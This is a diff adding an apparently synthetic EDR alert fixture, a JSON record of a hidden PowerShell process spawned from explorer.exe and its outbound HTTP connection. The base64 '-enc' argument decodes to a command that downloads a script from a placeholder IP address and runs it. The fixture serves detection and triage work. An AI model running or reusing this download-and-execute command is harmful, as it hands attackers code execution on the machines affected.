@@ -1,0 +1,38 @@
+{
+ "alert_id": "FRESH-05",
+ "title": "Hidden PowerShell with an encoded command made a web request",
+ "source": "EDR",
+ "host": "WS-SAL-27",
+ "description": "Encoded command line followed by an HTTP connection.",
+ "process_events": [
+  {
+   "timestamp": "2026-11-10T14:00:00Z",
+   "pid": 2000,
+   "ppid": 640,
+   "image": "C:\\Windows\\explorer.exe",
+   "command_line": "C:\\Windows\\Explorer.EXE",
+   "user": "CORP\\nwhite"
+  },
+  {
+   "timestamp": "2026-11-10T14:00:20Z",
+   "pid": 6300,
+   "ppid": 2000,
+   "image": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+   "command_line": "powershell.exe -w hidden -enc SQBFAFgAIAAoAE4AZQB3AC0ATwBiAGoAZQBjAHQAIABOAGUAdAAuAFcAZQBiAEMAbABpAGUAbgB0ACkALgBEAG8AdwBuAGwAbwBhAGQAUwB0AHIAaQBuAGcAKAAnAGgAdAB0AHAAOgAvAC8AMQA5ADgALgA1ADEALgAxADAAMAAuADIANQAwAC8AcwAuAHAAcwAxACcAKQA=",
+   "user": "CORP\\nwhite"
+  }
+ ],
+ "network_connections": [
+  {
+   "timestamp": "2026-11-10T14:00:22Z",
+   "pid": 6300,
+   "src_ip": "10.20.1.25",
+   "dst_ip": "198.51.100.250",
+   "dst_port": 80,
+   "protocol": "tcp",
+   "bytes_out": 350,
+   "bytes_in": 36000,
+   "domain": null
+  }
+ ]
+}
